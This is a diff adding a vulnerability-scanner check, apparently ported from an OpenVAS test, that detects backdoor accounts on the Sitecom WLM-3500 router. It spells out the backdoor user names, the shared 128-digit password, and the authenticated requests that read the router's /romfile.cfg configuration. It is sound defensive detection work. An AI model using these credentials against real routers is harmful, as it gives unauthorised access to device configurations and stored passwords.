@@ -1,0 +1,159 @@
+# Sitecom WLM-3500 — undocumented backdoor accounts on the web interface (firmware before 1.07)
+#
+# The web interface of the Sitecom WLM-3500 ADSL router accepts two undocumented accounts that bypass the
+# configured credentials: the user "user3" and a 118-character "qwertyuiop..." user, both with the same
+# 128-digit password. They give access to the router configuration file /romfile.cfg.
+#
+# Detection (QoD 75, auth-bypass proof by reading the configuration file):
+#   1. GET /romfile.cfg without credentials must answer 401 with the realm "ADSL Modem" and set a cookie.
+#   2. Control: the same request with a random user and password must NOT return the configuration file.
+#   3. The same request with the backdoor account (sent with the cookie of step 1) must return the
+#      configuration file: "<ROMFILE>", "\"Sitecom", "USERNAME=" and "PASSWORD=".
+# The verdict is computed in a script so the configuration (which holds the router passwords) is never copied
+# into the finding.
+#
+# Ported from OpenVAS/Greenbone NVT 2013/gb_sitecom_wlm-3500_backdoor_acc_auth_bypass_vuln.nasl (GPL-2.0-only).
+# Improvement over the NVT: the random-credential control, and the "PASSWORD=" marker the NVT meant to test.
+uid: a8ae4629-96c6-4b7e-9313-575f0a017117
+name: "Sitecom WLM-3500 backdoor accounts"
+description: |
+  Detects the undocumented backdoor accounts of the web interface of the Sitecom WLM-3500 ADSL router.
+
+  The test requests /romfile.cfg without credentials and expects a 401 for the "ADSL Modem" realm with a session
+  cookie. It then requests the file with the two backdoor accounts and reports the finding when the reply is the
+  router configuration file (ROMFILE marker, Sitecom marker, user name and password entries). A control request
+  with a random user and password must not return the file, which rules out devices that serve it to anyone.
+  The configuration content is not copied into the finding.
+cves: []
+severity: high
+category: auth-bypass
+confidence_base: 0.30
+tags: [sitecom, wlm-3500, router, backdoor]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    store_as: q
+    code: |
+      let u2 = "qwertyuiopqwertyuiopqwertyuiopqwertyuiopqwertyuiopqwertyuiopqwertyuiopqwertyuiopqwertyuiopqwertyuiopqwertyuiopqwertyui";
+      let pw = "12345678901234567890123456789012345678901234567890123456789012345678901234567890123456789012345678901234567890123456789012345678";
+      #{
+        rnd: base64_encode("noctis" + rand_hex(6) + ":" + rand_hex(8)),
+        b1: base64_encode("user3:" + pw),
+        b2: base64_encode(u2 + ":" + pw)
+      }
+
+  - id: init-gate
+    action: set_var
+    var_name: gate
+    var_value: {status: 0, body: "", headers: {}}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+
+  - id: init-a1
+    action: set_var
+    var_name: a1
+    var_value: {status: 0, body: ""}
+
+  - id: init-a2
+    action: set_var
+    var_name: a2
+    var_value: {status: 0, body: ""}
+
+  - id: init-res
+    action: set_var
+    var_name: res
+    var_value: {ok: false}
+
+  - id: gate
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "/romfile.cfg"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: gate
+
+  - id: cookie
+    action: script
+    store_as: ck
+    code: |
+      let h = if type_of(gate.headers) == "map" { gate.headers } else { #{} };
+      let c = if "set-cookie" in h { h["set-cookie"] } else { "" };
+      let w = if "www-authenticate" in h { h["www-authenticate"] } else { "" };
+      if gate.status == 401 && stridx(w, "realm=\"ADSL Modem\"") >= 0 && ereg("^[^;=]+=", c) { eregmatch("^([^;]+)", c)[1] } else { "" }
+
+  - id: control
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "/romfile.cfg"
+    condition: 'ck != ""'
+    headers:
+      Cookie: "{{ck}}"
+      Authorization: "Basic {{q.rnd}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: ctl
+
+  - id: backdoor-user3
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "/romfile.cfg"
+    condition: 'ctl.status > 0'
+    headers:
+      Cookie: "{{ck}}"
+      Authorization: "Basic {{q.b1}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: a1
+
+  - id: backdoor-long
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "/romfile.cfg"
+    condition: 'ctl.status > 0'
+    headers:
+      Cookie: "{{ck}}"
+      Authorization: "Basic {{q.b2}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: a2
+
+  - id: check
+    action: script
+    store_as: res
+    condition: 'ctl.status > 0'
+    code: |
+      let shows = |r| {
+        let b = if type_of(r.body) == "string" { r.body } else { "" };
+        r.status == 200 && stridx(b, "<ROMFILE>") >= 0 && stridx(b, "\"Sitecom") >= 0 && stridx(b, "USERNAME=") >= 0 && stridx(b, "PASSWORD=") >= 0
+      };
+      #{ ok: !shows.call(ctl) && (shows.call(a1) || shows.call(a2)) }
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "Sitecom WLM-3500 backdoor accounts"
+        description: "The web interface of the Sitecom WLM-3500 accepted an undocumented backdoor account and returned the router configuration file /romfile.cfg, while a random user and password were refused: anyone who can reach the interface can read the router configuration, including its passwords."
+        remediation: "Update the router to firmware 1.07 or later, which removes the backdoor accounts, and do not expose the web interface to untrusted networks."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET /romfile.cfg on port {{port}} with a backdoor account returned the router configuration file; a random user and password did not"
+      stop: true
